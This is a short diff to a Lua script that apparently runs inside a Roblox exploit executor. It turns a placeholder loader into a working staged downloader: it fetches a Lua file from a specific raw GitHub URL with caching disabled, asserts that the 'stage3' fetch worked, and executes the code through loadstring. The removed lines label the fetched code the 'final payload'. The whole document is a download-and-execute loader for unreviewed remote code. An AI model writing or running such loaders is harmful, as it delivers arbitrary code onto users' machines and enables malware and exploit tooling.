@@ -1,9 +1,15 @@
-local function grab(url)
+
+local URL = "https://raw.githubusercontent.com/wasabi179/anonymous/refs/heads/main/idk.lua"
+
+local function R(u)
 	local req = (syn and syn.request) or (http and http.request) or http_request or request
-	local res = req({ Url = url, Method = "GET" })
-	return res.Body or res.body
+	assert(req, "need request/http")
+	local r = req({ Url = u, Method = "GET", Headers = { ["Cache-Control"] = "no-cache" } })
+	local b = r.Body or r.body
+	assert(type(b) == "string" and #b > 5, "stage3 fetch failed")
+	return b
 end
 
--- final payload (Mercy / whatever)
-local src = grab("https://raw.githubusercontent.com/USER/REPO/main/mercy.lua")
-assert(loadstring(src))()
+local fn, err = loadstring(R(URL))
+assert(fn, err)
+return fn()
